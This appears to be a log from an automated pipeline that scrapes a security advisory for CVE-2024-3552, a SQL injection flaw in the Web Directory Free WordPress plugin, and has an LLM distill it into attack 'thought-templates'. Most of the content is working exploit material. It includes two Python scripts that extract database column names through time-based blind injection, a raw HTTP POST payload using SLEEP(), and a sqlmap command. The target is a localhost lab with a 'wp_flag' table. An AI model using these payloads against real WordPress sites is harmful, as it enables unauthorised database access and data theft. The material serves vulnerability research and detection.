@@ -1,0 +1,125 @@
+2026-08-09 11:50:18,308 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-jwg5-qqgr-9462
+2026-08-09 11:50:18,308 - INFO     - Advisory ID: GHSA-jwg5-qqgr-9462
+2026-08-09 11:50:18,308 - INFO     - Fetching via web scraping...
+2026-08-09 11:50:19,288 - INFO     - Found CVE ID(s): CVE-2024-3552
+2026-08-09 11:50:19,289 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 11:50:20,286 - INFO     - Fetching content from URL using undetected-chromedriver: https://wpscan.com/vulnerability/34b03ee4-de81-4fec-9f3d-e1bd5b94d136...
+2026-08-09 11:50:38,791 - INFO     - Found CVE ID(s): CVE-2024-3552
+2026-08-09 11:50:47,868 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 11:50:51,941 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection in WordPress Plugin (CVE-2024-3552, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability stems from improper neutralization of user-supplied input. Specifically, parameters handled by AJAX actions (such as `locations_ids[]` within the `w2dc_get_map_marker_info` action) are directly concatenated or passed into SQL queries without adequate sanitization, escaping, or parameterization, allowing attackers to manipulate query logic.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The application exposes an AJAX endpoint at `/wp-admin/admin-ajax.php`.
+- **Vulnerable Parameter**: The parameter `locations_ids[]` associated with the `w2dc_get_map_marker_info` action accepts unsanitized input that flows directly into database operations.
+- **Blind SQL Injection Technique**: Because direct query results may not be reflected in the application's immediate response, the attack relies on time-based inferential techniques (using conditional `SLEEP()` functions) to extract data character by character or enumerate database structures (tables, columns, and rows).
+
+**Detection / Verification Strategy**:
+1. Target the WordPress AJAX endpoint (`/wp-admin/admin-ajax.php`).
+2. Send a POST request specifying the vulnerable `action` parameter (`w2dc_get_map_marker_info`).
+3. Inject a time-based payload containing a conditional delay (e.g., using `IF(..., SLEEP(3), 0)`) inside the `locations_ids[]` array parameter.
+4. Measure the server response time; a significant delay (greater than 2 seconds) indicates that the condition evaluated to true, confirming the presence of the SQL injection vulnerability.
+
+**Concrete Example Analysis**:
+The provided Python scripts demonstrate a time-based blind SQL injection exploit targeting CVE-2024-3552. 
+
+Here is the key snippet from `script.py` showing how the payload is constructed and delivered via the vulnerable endpoint:
+
+```python
+import requests
+import time
+
+result=[]
+url = "http://localhost:8080/wp-admin/admin-ajax.php"
+for num in range(0,2):
+    name=""
+    for index in range(1,10): 
+        for ascii_code in range(32, 127):
+            payload = f"1 AND (SELECT 1 FROM (SELECT IF(ASCII(SUBSTRING((SELECT column_name FROM information_schema.columns WHERE table_name='wp_flag' AND table_schema=database() LIMIT 1 OFFSET {num}),{index},1))={ascii_code}, SLEEP(3), 0)) AS a)"
+            data = {
+                "action": "w2dc_get_map_marker_info",
+                "locations_ids[]": payload
+            }
+
+            start = time.time()
+            requests.post(url, data=data)
+            duration = time.time() - start
+            if(duration > 2):
+                name+=chr(ascii_code)
+    print(name)
+    result.append(name)
+print(result)
+```
+
+Additionally, `script2.py` illustrates enumeration of column counts using a similar time-based approach:
+
+```python
+import requests
+import time
+
+url = "http://localhost:8080/wp-admin/admin-ajax.php"
+
+for num in range(1, 20):
+    payload = f"1 AND (SELECT 1 FROM (SELECT IF((SELECT COUNT(*) FROM information_schema.columns WHERE table_name=CHAR(119,112,95,102,108,97,103) AND table_schema=database())={num}, SLEEP(3), 0)) AS a)"
+    data = {
+        "action": "w2dc_get_map_marker_info",
+        "locations_ids[]": payload
+    }
+
+    start = time.time()
+    requests.post(url, data=data)
+    duration = time.time() - start
+    if duration > 2:
+        print(f"number of columns in wp_flag: {num}")
+        break
+```
+
+**Why it works**: The backend takes the value passed in `locations_ids[]` and safely or unsafely incorporates it into an SQL query executed against the database. By appending `AND (SELECT 1 FROM (SELECT IF(..., SLEEP(3), 0)) AS a)`, the attacker forces the database to execute a conditional sleep statement. If the guessed character or count matches (`={ascii_code}` or `={num}`), the database delays its response for 3 seconds, which the script detects by measuring elapsed round-trip time (`duration > 2`).
+2026-08-09 11:50:51,944 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 11:50:55,180 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection in Web Directory Free WordPress Plugin < 1.7.0 (CVE-2024-3552, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability stems from improper input validation and lack of sanitization or parameterization of user-supplied input. Specifically, values retrieved from an array parameter (`$_POST['locations_ids']`) are processed iteratively and concatenated directly into a database query string without being escaped or prepared via placeholders, allowing attackers to manipulate the SQL statement structure.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The application exposes an AJAX endpoint via WordPress's core routing mechanism at `/wp-admin/admin-ajax.php`.
+- **Parameter Manipulation**: The endpoint expects an action parameter (`action=w2dc_get_map_marker_info`) alongside an array parameter (`locations_ids[]`). 
+- **Payload Delivery**: Because individual elements of the `locations_ids[]` array are appended directly to the SQL query without bounds or type checking, an attacker can append logical operators and subqueries (such as time-based blind SQL injection payloads utilizing `SLEEP()`).
+- **Confirmation Mechanism**: By injecting time-based delay instructions, the execution time of the HTTP response varies conditionally based on whether the injected database expression evaluates to true or false.
+
+**Detection / Verification Strategy**:
+1. Target the WordPress AJAX endpoint (`/wp-admin/admin-ajax.php`) with the specific action parameter corresponding to the vulnerable controller function (`action=w2dc_get_map_marker_info`).
+2. Supply a malicious array payload injected into the `locations_ids[]` parameter (e.g., appending a conditional `SLEEP` statement).
+3. Measure the HTTP response latency to verify if the server's execution time responds to the injected sleep commands, indicating successful evaluation of arbitrary SQL commands by the backend database.
+4. Alternatively, use automated scanners like `sqlmap` to verify the parameter's vulnerability.
+
+**Concrete Example Analysis**:
+The vulnerability resides in `ajax-controller.php` within the `w2dc_ajax_controller` class and its `get_map_marker_info` method. The code takes values from the POST request array directly and concatenates them into the query string:
+
+```bash
+$row = $wpdb->get_row("SELECT * FROM {$wpdb->w2dc_locations_relationships} WHERE id=".$location_id, ARRAY_A);
+```
+
+An attacker can exploit this insecure concatenation using the following HTTP POST request containing a time-based blind SQL injection payload:
+
+```http
+POST /wp-admin/admin-ajax.php HTTP/1.1
+Host: localhost:8080
+Content-Length: 110
+Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+action=w2dc_get_map_marker_info&locations_ids[]=1 AND (SELECT 1 FROM (SELECT IF(1=1,SLEEP(5),0)) AS a)
+```
+
+Automated verification can also be executed using `sqlmap` against the vulnerable parameter:
+
+```bash
+sqlmap -u "http://localhost:8080/wp-admin/admin-ajax.php" \
+  --data="action=w2dc_get_map_marker_info&locations_ids[]=1" \
+  -p "locations_ids[]" \
+  --batch --current-db --threads=5
+```
+
+This interaction confirms that the parameter `locations_ids[]` is vulnerable to `MySQL >= 5.0.12 AND time-based blind (query SLEEP)` injections, confirming that input flows directly into database execution routines without sanitization.
